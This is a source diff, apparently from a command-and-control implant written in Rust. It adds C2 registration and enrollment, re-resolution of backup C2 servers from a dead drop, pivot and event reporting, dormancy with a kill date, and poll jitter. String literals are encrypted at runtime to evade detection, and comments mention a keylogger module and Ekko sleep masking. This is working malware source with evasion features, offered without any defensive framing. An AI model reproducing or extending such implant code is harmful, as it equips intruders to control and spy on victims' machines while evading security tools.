+            // signature; the hello then goes out without one (legacy path).
+            let enroll_sig = match &identity {
+                Some(id) => http_enroll(&c, &b, &config, id, &hwid).await.unwrap_or_default(),
+                None => String::new(),
+            };
 
             // Fresh hello per attempt: the HMAC covers the registration
             // timestamp, so a stale hello would fail freshness checks.
@@ -839,6 +1106,10 @@ async fn run_http_mode(
                 interfaces: crate::utils::get_network_interfaces(),
                 hibernation_mode: false,
                 task_batch_size: config.task_batch_size,
+                dep_report: deps::checkin_report(),
+                country: country_tag.clone(),
+                enroll_pubkey: identity.as_ref().map(|i| i.pubkey_b64()).unwrap_or_default(),
+                enroll_sig,
             };
 
             match http_transport::register(&c, &b, &hello).await {
@@ -855,8 +1126,13 @@ async fn run_http_mode(
                     let jitter = rand::thread_rng().gen_range(0..=base_delay / 2);
                     let delay = base_delay + jitter;
                     reg_attempts = reg_attempts.saturating_add(1);
+                    // after repeated registration failures, re-resolve
+                    // backup C2s from the configured dead drop.
+                    if reg_attempts >= 3 {
+                        maybe_resolve_dead_drop(&config, &mut fb_mgr, &mut last_dead_drop, config.debug).await;
+                    }
                     if config.debug {
-                        eprintln!("{} ({}:{}): {} ({} {}, {} {}s)",
+                        crate::debug_eprintln!("{} ({}:{}): {} ({} {}, {} {}s)",
                             aes_str!("[-] HTTP register failed"), resolved.host, resolved.port, e,
                             aes_str!("attempt"), reg_attempts, aes_str!("retrying in"), delay);
                     }
@@ -865,14 +1141,17 @@ async fn run_http_mode(
             }
         };
 
-        if config.debug { println!("{} {}", aes_str!("[+] HTTP registered at"), base); }
+        if config.debug { crate::debug_println!("{} {}", aes_str!("[+] HTTP registered at"), base); }
+
+        // deliver any pending self-update status report on the fresh session.
+        self_update::send_pending_report(&tx).await;
 
         // Process initial commands from registration
         for cmd in initial_cmds {
             process_http_command(
                 &cmd, &verify_key, &mut last_counter,
                 &proxy_handle, &rportfwd_handles, &ext_manager, &job_mgr,
-                &active_host, &tx, &pivot_mgr,
+                &active_host, &config.build_id, &tx, &pivot_mgr,
             ).await;
         }
 
@@ -888,7 +1167,16 @@ async fn run_http_mode(
                     Some(http_transport::OutboundItem::Result(resp)) => outbox.push(resp, config.debug),
                     Some(http_transport::OutboundItem::Pivot(frame)) => {
                         if let Err(e) = http_transport::send_pivot_frame(&client, &base, &token, &frame, &mut uris, &ep_profile).await {
-                            if config.debug { eprintln!("{}: {}", aes_str!("[-] Pivot frame send failed (dropped)"), e); }
+                            if config.debug { crate::debug_eprintln!("{}: {}", aes_str!("[-] Pivot frame send failed (dropped)"), e); }
+                            if matches!(e, http_transport::HttpFailure::SessionInvalid(_)) { continue 'session; }
+                        }
+                    }
+                    // Ledger records: best-effort immediate send; a failed
+                    // send stays in the local dep log (losses never corrupt
+                    // a live stream, unlike pivot frames).
+                    Some(http_transport::OutboundItem::DepEvent(ev)) => {
+                        if let Err(e) = http_transport::send_dep_event(&client, &base, &token, &ev, &mut uris, &ep_profile).await {
+                            if config.debug { crate::debug_eprintln!("{}: {}", aes_str!("[-] Dep event send failed (dropped)"), e); }
                             if matches!(e, http_transport::HttpFailure::SessionInvalid(_)) { continue 'session; }
                         }
                     }
@@ -904,11 +1192,11 @@ async fn run_http_mode(
                     Ok(()) => outbox.pop(),
                     Err(http_transport::HttpFailure::Transport(e)) => {
                         outbox.note_send_failure(config.debug);
-                        if config.debug { eprintln!("{}: {}", aes_str!("[-] Result send failed (queued)"), e); }
+                        if config.debug { crate::debug_eprintln!("{}: {}", aes_str!("[-] Result send failed (queued)"), e); }
                         break; // C2 unreachable; retry next cycle
                     }
                     Err(http_transport::HttpFailure::SessionInvalid(e)) => {
-                        if config.debug { eprintln!("{}: {}", aes_str!("[-] Session rejected on send - re-registering"), e); }
+                        if config.debug { crate::debug_eprintln!("{}: {}", aes_str!("[-] Session rejected on send - re-registering"), e); }
                         continue 'session;
                     }
                 }
@@ -926,7 +1214,7 @@ async fn run_http_mode(
                         let action = process_http_command(
                             &cmd, &verify_key, &mut last_counter,
                             &proxy_handle, &rportfwd_handles, &ext_manager, &job_mgr,
-                            &active_host, &tx, &pivot_mgr,
+                            &active_host, &config.build_id, &tx, &pivot_mgr,
                         ).await;
 
                         match action {
@@ -950,13 +1238,13 @@ async fn run_http_mode(
                 Err(http_transport::HttpFailure::SessionInvalid(e)) => {
                     // Server no longer knows this token (prune, restart):
                     // re-register instead of polling the decoy page forever.
-                    if config.debug { eprintln!("{}: {}", aes_str!("[-] Session invalid - re-registering"), e); }
+                    if config.debug { crate::debug_eprintln!("{}: {}", aes_str!("[-] Session invalid - re-registering"), e); }
                     continue 'session;
                 }
                 Err(http_transport::HttpFailure::Transport(e)) => {
                     poll_failures = poll_failures.saturating_add(1);
                     if config.debug {
-                        eprintln!("{}: {} ({}/{})", aes_str!("[-] Poll error"), e, poll_failures, MAX_POLL_FAILURES);
+                        crate::debug_eprintln!("{}: {} ({}/{})", aes_str!("[-] Poll error"), e, poll_failures, MAX_POLL_FAILURES);
                     }
                     if poll_failures >= MAX_POLL_FAILURES {
                         // Endpoint looks dead: count it and re-register,
@@ -975,7 +1263,16 @@ async fn run_http_mode(
                     Some(http_transport::OutboundItem::Result(resp)) => outbox.push(resp, config.debug),
                     Some(http_transport::OutboundItem::Pivot(frame)) => {
                         if let Err(e) = http_transport::send_pivot_frame(&client, &base, &token, &frame, &mut uris, &ep_profile).await {
-                            if config.debug { eprintln!("{}: {}", aes_str!("[-] Pivot frame send failed (dropped)"), e); }
+                            if config.debug { crate::debug_eprintln!("{}: {}", aes_str!("[-] Pivot frame send failed (dropped)"), e); }
+                            if matches!(e, http_transport::HttpFailure::SessionInvalid(_)) { continue 'session; }
+                        }
+                    }
+                    // Ledger records: best-effort immediate send; a failed
+                    // send stays in the local dep log (losses never corrupt
+                    // a live stream, unlike pivot frames).
+                    Some(http_transport::OutboundItem::DepEvent(ev)) => {
+                        if let Err(e) = http_transport::send_dep_event(&client, &base, &token, &ev, &mut uris, &ep_profile).await {
+                            if config.debug { crate::debug_eprintln!("{}: {}", aes_str!("[-] Dep event send failed (dropped)"), e); }
                             if matches!(e, http_transport::HttpFailure::SessionInvalid(_)) { continue 'session; }
                         }
                     }
@@ -986,6 +1283,9 @@ async fn run_http_mode(
             // 4. Sleep with jitter (active mode: fast fixed poll, no
             // jitter). Consecutive transport failures back the sleep off
             // exponentially (cap 5 min) so a sick server is not hammered.
+            // a dormancy armed this cycle takes effect before the
+            // next poll (dormancy wake sources: deadline, wake file).
+            lifecycle::dormancy::park_if_dormant(config.kill_date).await;
             let sleep_duration = if is_active_mode {
                 std::time::Duration::from_millis(500)
             } else {
@@ -993,7 +1293,13 @@ async fn run_http_mode(
                 let jitter_ms = if base_jitter_max > 0 {
                     rand::thread_rng().gen_range(base_jitter_min..=base_jitter_max.max(base_jitter_min)) as u64
                 } else { 0 };
-                let base = std::time::Duration::from_millis(base_ms + jitter_ms);
+                // Config percentage jitter widens the poll sleep on top of
+                // the builder-baked ms jitter; 0/0 (default) adds nothing.
+                let (pct_min, pct_max) = crate::config::config().agent.jitter_pct_bounds_ms(base_ms);
+                let pct_jitter_ms = if pct_max > 0 {
+                    rand::thread_rng().gen_range(pct_min..=pct_max)
+                } else { 0 };
+                let base = std::time::Duration::from_millis(base_ms + jitter_ms + pct_jitter_ms);
                 let factor = 1u32 << poll_failures.min(4);
                 std::cmp::min(base * factor, std::time::Duration::from_secs(300))
             };
@@ -1027,6 +1333,7 @@ async fn process_http_command(
     ext_manager: &Arc<Mutex<ExtensionManager>>,
     job_mgr: &Arc<Mutex<JobManager>>,
     c2_host: &str,
+    build_id: &str,
     tx: &tokio::sync::mpsc::Sender<Vec<u8>>,
     pivot_mgr: &Arc<tokio::sync::Mutex<PivotManager>>,
 ) -> handlers::AgentAction {
@@ -1055,6 +1362,8 @@ async fn process_http_command(
         c2_host: c2_host.to_string(),
         tx: tx.clone(),
         pivot_mgr: pivot_mgr.clone(),
+        verify_key: *verify_key,
+        build_id: build_id.to_string(),
     };
 
     // Create an owned SecuredCommand for dispatch
@@ -1098,6 +1407,76 @@ fn compute_auth_hmac(challenge_key_b64: &str, build_id: &str, exe_id: &str, time
     }
 }
 
+/// A7: resolve the effective country/region tag for the hello metadata.
+/// The RCM_COUNTRY environment variable overrides the build config value;
+/// empty means the field is omitted (default, backward-compatible).
+pub fn resolve_country(config: &C2Config) -> String {
+    match std::env::var(aes_str!("RCM_COUNTRY")) {
+        Ok(v) if !v.is_empty() => v,
+        _ => config.country.clone(),
+    }
+}
+
+/// A7: dead-drop re-resolution hook for both transport loops. Cadence is
+/// limited by dead_drop.refresh_secs; the blocking resolver runs off the
+/// async executor and its candidates are injected into the fallback manager
+/// behind the embedded endpoints.
+async fn maybe_resolve_dead_drop(
+    config: &C2Config,
+    fb_mgr: &mut fallback::FallbackManager,
+    last_resolve: &mut std::time::Instant,
+    debug: bool,
+) {
+    let refresh_secs = config.dead_drop.as_ref()
+        .map(|d| d.refresh_secs.max(60))
+        .unwrap_or(300);
+    if last_resolve.elapsed().as_secs() < refresh_secs {
+        return;
+    }
+    let resolver = match deaddrop::resolver_from_config(config) {
+        Some(r) => r,
+        None => return,
+    };
+    *last_resolve = std::time::Instant::now();
+    let eps = match tokio::task::spawn_blocking(move || resolver.fetch_candidates()).await {
+        Ok(eps) => eps,
+        Err(_) => return,
+    };
+    let added = fb_mgr.inject_dynamic_endpoints(eps);
+    if debug && added > 0 {
+        crate::debug_eprintln!("{}: {}", aes_str!("[*] Dead-drop resolver added endpoints"), added);
+    }
+}
+
+/// A7 HTTP enrollment: request a challenge nonce from the listener and sign
+/// it with the machine identity key. Returns the base64 signature for the
+/// hello's enroll_sig field, or None when the endpoint is unavailable (old
+/// server) or the exchange failed.
+async fn http_enroll(
+    client: &reqwest::Client,
+    base: &str,
+    config: &C2Config,
+    identity: &identity::AgentIdentity,
+    hwid: &str,
+) -> Option<String> {
+    let url = format!("{}{}", base, aes_str!("/enroll"));
+    // Wire keys must stay stable on the wire; aes_str! keeps the literals
+    // out of the binary string pool (decrypted only at runtime), same
+    // convention as keylogger.rs / scripting helpers.
+    let body = serde_json::json!({
+        aes_str!("build_id").as_str(): config.build_id,
+        aes_str!("computer_id").as_str(): hwid,
+        aes_str!("pubkey").as_str(): identity.pubkey_b64(),
+    });
+    let resp = client.post(&url).json(&body).send().await.ok()?;
+    if !resp.status().is_success() {
+        return None;
+    }
+    let bytes = resp.bytes().await.ok()?;
+    let challenge: crate::common::EnrollChallenge = serde_json::from_slice(&bytes).ok()?;
+    identity.sign_enrollment(&challenge.nonce, &config.build_id).ok()
+}
+
 
 #[cfg(test)]
 mod tests {
@@ -1120,3 +1499,4 @@ mod tests {
         assert_eq!(classify_sleep_mask("EKKO"), SleepMaskKind::Ekko);
     }
 }
+pub mod kerb;
